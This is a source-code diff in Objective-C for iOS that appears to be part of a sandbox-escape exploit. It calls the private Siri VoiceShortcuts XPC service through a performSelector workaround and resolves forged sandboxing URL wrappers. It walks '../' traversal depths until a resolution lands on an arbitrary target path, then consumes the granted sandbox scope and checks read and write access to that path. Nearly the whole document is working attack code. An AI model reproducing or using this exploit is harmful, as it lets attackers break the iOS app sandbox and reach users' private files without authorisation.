@@ -94,6 +94,19 @@ int bs_release(int64_t handle) {
 
 #pragma mark - VoiceShortcuts
 
+// initWithMachServiceName:options: is API_UNAVAILABLE(ios) in the SDK but the
+// class implements it at runtime, so go through performSelector.
+static NSXPCConnection *bs_conn(NSString *name) {
+    id conn = [NSXPCConnection alloc];
+#pragma clang diagnostic push
+#pragma clang diagnostic ignored "-Warc-performSelector-leaks"
+    conn = [conn performSelector:NSSelectorFromString(@"initWithMachServiceName:options:")
+                      withObject:name
+                      withObject:nil];
+#pragma clang diagnostic pop
+    return (NSXPCConnection *)conn;
+}
+
 static BOOL bs_connect(char **err) {
     if (gProxy) return YES;
 
@@ -102,8 +115,7 @@ static BOOL bs_connect(char **err) {
     Protocol *proto = NSProtocolFromString(@"VCVoiceShortcutManagerXPCInterface");
     if (!proto) { FAIL(err, @"VCVoiceShortcutManagerXPCInterface unavailable"); return NO; }
 
-    gConn = [[NSXPCConnection alloc] initWithMachServiceName:@"com.apple.siri.VoiceShortcuts.xpc"
-                                                     options:0];
+    gConn = bs_conn(@"com.apple.siri.VoiceShortcuts.xpc");
     if (!gConn) { FAIL(err, @"cannot reach com.apple.siri.VoiceShortcuts.xpc"); return NO; }
 
     gConn.remoteObjectInterface = [NSXPCInterface interfaceWithProtocol:proto];
@@ -119,8 +131,8 @@ static BOOL bs_connect(char **err) {
     return YES;
 }
 
-static FPSandboxingURLWrapper *bs_resolve(NSData *data, NSError **outErr, NSTimeInterval t) {
-    __block FPSandboxingURLWrapper *wrapper = nil;
+static id bs_resolve(NSData *data, NSError **outErr, NSTimeInterval t) {
+    __block id wrapper = nil;
     __block NSError *err = nil;
     dispatch_semaphore_t sema = dispatch_semaphore_create(0);
 
@@ -168,7 +180,7 @@ static NSData *bs_carrier(NSString **blobOut, char **err) {
     if (!boot) return nil;
 
     NSError *rerr = nil;
-    FPSandboxingURLWrapper *bw = bs_resolve(boot, &rerr, 8);
+    id bw = bs_resolve(boot, &rerr, 8);
     if (!bw) { FAIL(err, [NSString stringWithFormat:@"bootstrap resolve: %@", rerr.localizedDescription]); return nil; }
     if (consume_scope(bw) < 0) LOG(@"bootstrap returned no scope (continuing)");
 
@@ -227,7 +239,7 @@ int bs_grant(const char *target_cstr, char **error) {
     // Resolve the carrier once to learn the real provider root, then walk the
     // "../" depth until the provider lands exactly on the target.
     NSError *rerr = nil;
-    FPSandboxingURLWrapper *cw = bs_resolve(carrier, &rerr, 8);
+    id cw = bs_resolve(carrier, &rerr, 8);
     NSString *rootPath = nil;
     @try { rootPath = [[cw valueForKey:@"url"] path]; } @catch (__unused NSException *e) {}
     if (cw) consume_scope(cw);
@@ -253,9 +265,22 @@ int bs_grant(const char *target_cstr, char **error) {
         free(forged_bytes);
 
         NSError *e = nil;
-        FPSandboxingURLWrapper *w = bs_resolve(forged, &e, 8);
+        id w = bs_resolve(forged, &e, 8);
         if (!w) { LOG(@"depth %ld: %@", (long)d, e.localizedDescription ?: @"no wrapper"); continue; }
 
         NSString *resolved = nil;
         @try { resolved = [[w valueForKey:@"url"] path]; } @catch (__unused NSException *x) {}
-        LOG
+        LOG(@"depth %ld -> %@", (long)d, resolved ?: @"(nil)");
+
+        if (!resolved || ![resolved.stringByStandardizingPath isEqualToString:target]) continue;
+
+        int64_t handle = consume_scope(w);
+        if (handle < 0) { LOG(@"depth %ld: no scope in reply", (long)d); continue; }
+
+        int after = access(target.fileSystemRepresentation, R_OK | W_OK);
+        LOG(@"consumed handle %lld, writable=%@", handle, after == 0 ? @"yes" : @"no");
+        if (after == 0) return 0;
+    }
+
+    return FAIL(error, @"no depth resolved to the target");
+}
